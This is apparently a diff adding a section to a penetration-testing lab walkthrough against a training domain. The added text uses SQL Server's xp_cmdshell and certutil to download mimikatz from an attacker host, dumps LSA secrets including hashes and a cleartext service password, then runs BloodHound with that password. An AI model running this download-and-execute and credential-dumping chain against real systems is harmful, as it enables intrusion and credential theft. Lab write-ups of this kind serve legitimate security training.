@@ -893,4 +893,92 @@ C:\Windows\system32>
 
 ```
 
-mimikatz is uploaded
+mimikatz is uploaded using the same technique:
+
+```
+SQL> exec xp_cmdshell 'certutil.exe -urlcache -split -f http://172.16.7.240:8000/mimikatz.exe c:\users\public\mimikatz.exe'
+output                                                                                                                                                                                                                                                            
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   
+
+****  Online  ****                                                                                                                                                                                                                                                
+
+  000000  ...                                                                                                                                                                                                                                                     
+
+  14ae00                                                                                                                                                                                                                                                          
+
+CertUtil: -URLCache command completed successfully.                                                                                                                                                                                                               
+
+NULL                                        
+```
+
+running minikatz
+
+```
+c:\Users\Public>.\mimikatz.exe
+.\mimikatz.exe
+
+  .#####.   mimikatz 2.2.0 (x64) #19041 Sep 19 2022 17:44:08
+ .## ^ ##.  "A La Vie, A L'Amour" - (oe.eo)
+ ## / \ ##  /*** Benjamin DELPY `gentilkiwi` ( benjamin@gentilkiwi.com )
+ ## \ / ##       > https://blog.gentilkiwi.com/mimikatz
+ '## v ##'       Vincent LE TOUX             ( vincent.letoux@gmail.com )
+  '#####'        > https://pingcastle.com / https://mysmartlogon.com ***/
+
+mimikatz # privilege::debug
+Privilege '20' OK
+
+```
+
+dumping lsa secrets reveals a password, which matches with the user mssqlsvc:
+
+```
+mimikatz # lsadump::secrets
+Domain : SQL01
+SysKey : 2cdbbee2d1fb9cfb7cf7189fa66971a6
+
+Local name : SQL01 ( S-1-5-21-3827174835-953655006-33323432 )
+Domain name : INLANEFREIGHT ( S-1-5-21-3327542485-274640656-2609762496 )
+Domain FQDN : INLANEFREIGHT.LOCAL
+
+Policy subsystem is : 1.18
+LSA Key(s) : 1, default {271ef2d8-a7e6-cb85-8c70-fbdc47141c2e}
+  [00] {271ef2d8-a7e6-cb85-8c70-fbdc47141c2e} bd86a206ac6981922ddbab4e0b2d37517dd963ace517b5203892f6ad94beea7f
+
+Secret  : $MACHINE.ACC
+cur/hex : d3 07 7b e0 65 76 4c e0 2e 2d 70 1b e5 8d 3e 20 57 f6 2a 4e 3e ab 4d 31 e0 a5 b1 86 7a 63 55 88 c6 1a e4 63 f3 c4 c9 bc 7e 2c 5f 17 4b 05 1b 43 14 f9 43 4f 82 88 55 66 a0 5b 2a 58 08 5b 09 f4 11 66 19 c8 a3 d5 68 03 c0 9c b1 02 98 65 0d 8a 8f 02 82 ba 30 7b d2 f4 11 54 bb 5f 0d 2a eb 91 7d 55 a2 4f c3 40 b1 13 72 0e eb 3b 46 4f 78 aa e3 54 4b 5a 4f ba d5 3a e5 f9 e5 4f c3 c5 27 06 a9 0e 17 03 62 ce 6f de 01 e9 9e 75 11 40 e5 12 5b 07 02 00 ef 37 08 c0 70 dc 48 5b 0a b8 0b 08 72 ef e3 21 db 22 2f 86 51 2a c4 52 f1 e1 cb 2f 40 76 fb 61 5b 4a d0 cc 23 66 be 50 ae aa 8e 9c 8b 88 b0 47 30 c0 b9 55 de d9 ea 02 17 0a 5f 27 02 a7 b7 98 91 1a fb 4c 23 31 0a 8c a1 fb 8a b7 9b f9 11 97 b1 11 ce a0 81 06 de 90 b6 43 e2 0b 
+    NTLM:e26f732c950715d1df040b6ea540f6db
+    SHA1:225a4494807123177e942cf9d1fe207613711f42
+old/text: ;6bu^ur;mJ&ES&#Iu)CQZeckLZsyN >AgIv4DZ^&EX,Wu.ahRkT%c3)R+c&xcu_:]n#V1V.j[=+GTjk?l)z OaU8!c^\#`s?8/E!xy^itE>kYiBcSgohVb$P
+    NTLM:6991907663e3f68922d24ac9a573e2c3
+    SHA1:33058b24d5882f1dd18ce81988aa64226e2879b5
+
+Secret  : DefaultPassword
+cur/text: Sup3rS3cur3maY5ql$3rverE
+
+Secret  : DPAPI_SYSTEM
+cur/hex : 01 00 00 00 97 b7 06 17 65 87 1c d4 f9 16 f1 38 e8 18 8f f4 38 30 de b6 0d 9f 2f af c1 2d b6 54 50 e5 7f 92 8b b6 71 a1 e1 b3 d7 64 
+    full: 97b7061765871cd4f916f138e8188ff43830deb60d9f2fafc12db65450e57f928bb671a1e1b3d764
+    m/u : 97b7061765871cd4f916f138e8188ff43830deb6 / 0d9f2fafc12db65450e57f928bb671a1e1b3d764
+old/hex : 01 00 00 00 51 9c 86 b4 cb dc 97 8b 35 9b c0 39 17 34 16 62 31 98 c1 07 ce 7d 9f 94 fc e7 2c d9 59 8a c6 07 10 78 7c 0d 9a 56 ce 0b 
+    full: 519c86b4cbdc978b359bc039173416623198c107ce7d9f94fce72cd9598ac60710787c0d9a56ce0b
+    m/u : 519c86b4cbdc978b359bc039173416623198c107 / ce7d9f94fce72cd9598ac60710787c0d9a56ce0b
+
+Secret  : NL$KM
+cur/hex : a2 52 9d 31 0b b7 1c 75 45 d6 4b 76 41 2d d3 21 c6 5c dd 04 24 d3 07 ff ca 5c f4 e5 a0 38 94 14 91 64 fa c7 91 d2 0e 02 7a d6 52 53 b4 f4 a9 6f 58 ca 76 00 dd 39 01 7d c5 f7 8f 4b ab 1e dc 63 
+old/hex : a2 52 9d 31 0b b7 1c 75 45 d6 4b 76 41 2d d3 21 c6 5c dd 04 24 d3 07 ff ca 5c f4 e5 a0 38 94 14 91 64 fa c7 91 d2 0e 02 7a d6 52 53 b4 f4 a9 6f 58 ca 76 00 dd 39 01 7d c5 f7 8f 4b ab 1e dc 63 
+
+Secret  : _SC_MSSQL$SQLEXPRESS / service 'MSSQL$SQLEXPRESS' with username : NT Service\MSSQL$SQLEXPRESS
+
+Secret  : _SC_SQLTELEMETRY$SQLEXPRESS / service 'SQLTELEMETRY$SQLEXPRESS' with username : NT Service\SQLTELEMETRY$SQLEXPRESS
+
+mimikatz # 
+
+```
+
+mssqlsvc:Sup3rS3cur3maY5ql$3rverE
+
+```
+sudo bloodhound-ce-python -u 'mssqlsvc' -p 'Sup3rS3cur3maY5ql$3rverE' -ns 172.16.7.3 -d inlanefreight.local -c all --zip
+
+```
